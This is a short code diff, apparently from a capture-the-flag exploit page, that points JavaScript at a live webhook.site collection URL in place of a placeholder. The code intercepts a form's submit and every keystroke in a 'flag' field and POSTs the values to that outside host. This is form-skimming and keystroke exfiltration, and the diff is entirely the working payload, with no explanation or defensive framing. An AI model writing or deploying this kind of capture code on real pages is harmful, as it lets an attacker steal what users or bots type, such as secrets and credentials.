@@ -30,7 +30,7 @@
       e.preventDefault();  // Stop actual submission if needed
       const flagValue = document.querySelector('input[name="flag"]').value;
       // Send to your webhook (adjust URL)
-      fetch('https://your-webhook.site/log', {
+      fetch('https://webhook.site/30a03497-236c-4159-8b0c-d7c1de69455f/log', {
         method: 'POST',
         body: JSON.stringify({ flag: flagValue }),
         headers: { 'Content-Type': 'application/json' }
@@ -42,7 +42,7 @@
 
     // Optional: Monitor typing if the bot sends keys
     document.querySelector('input[name="flag"]').addEventListener('input', (e) => {
-      fetch('https://your-webhook.site/log', {
+      fetch('https://webhook.site/30a03497-236c-4159-8b0c-d7c1de69455f/log', {
         method: 'POST',
         body: JSON.stringify({ partialFlag: e.target.value })
       });
